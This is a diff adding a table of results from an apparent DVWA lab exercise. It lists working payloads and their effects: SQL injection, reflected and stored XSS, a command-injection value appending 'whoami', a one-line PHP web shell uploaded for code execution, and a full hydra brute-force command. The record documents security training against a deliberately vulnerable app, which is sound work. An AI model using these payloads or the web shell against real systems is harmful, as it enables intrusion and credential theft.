@@ -1,0 +1,7 @@
+Payload | Vulnerability | DVWA Level | Result
+' OR '1'='1 | SQL Injection | Low | Bypassed query filter, dumped all 5 users (admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith)
+<script>alert('XSS')</script> | XSS Reflected | Low | JavaScript executed immediately, alert popup "XSS" displayed
+<script>alert('Stored XSS')</script> | XSS Stored | Low | Payload persisted in guestbook DB, alert popup fires on every page load
+127.0.0.1 ; whoami | Command Injection | Low | Ping executed + whoami output "www-data" appended to response
+<?php system($_GET["cmd"]); ?> (shell.php) | Unrestricted File Upload | Low | File uploaded to /hackable/uploads/shell.php with no validation; shell.php?cmd=id returned uid=33(www-data) gid=33(www-data) groups=33(www-data) confirming RCE
+hydra -l admin -P /usr/share/wordlists/rockyou.txt 192.168.56.103 http-get-form "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:Login failed" -V | Brute Force | Low | 16,000+ attempts sent with no lockout; correct password "password" found among candidates tried
